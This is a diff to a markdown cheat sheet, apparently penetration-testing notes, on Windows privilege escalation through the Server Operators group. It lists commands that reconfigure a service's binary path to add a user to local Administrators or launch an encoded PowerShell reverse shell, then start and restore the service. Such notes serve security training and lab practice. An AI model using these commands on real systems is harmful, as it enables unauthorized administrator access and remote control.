@@ -235,7 +235,7 @@ SERVER OPERATORS ESCALATION
 |Check Group|`whoami /groups \| findstr "Server Operators"`|
 |Query Service|`sc qc <ServiceName>`|
 |Check Perms|`.\PsService.exe security <ServiceName>`|
-|Modify Path (Add Admin)|`sc config <Svc> binPath= "cmd /c net localgroup Administrators <user> /add"`|
+|Modify Path (Add Admin)|`sc config <Svc> binPath= "cmd /c net localgroup Administrators forend /add"`|
 |Modify Path (Rev Shell)|`sc config <Svc> binPath= "cmd /c powershell -e <b64>"`|
 |Trigger Service|`sc start <ServiceName>`|
 |Restore Path|`sc config <Svc> binPath= "<ORIGINAL_PATH>"`|
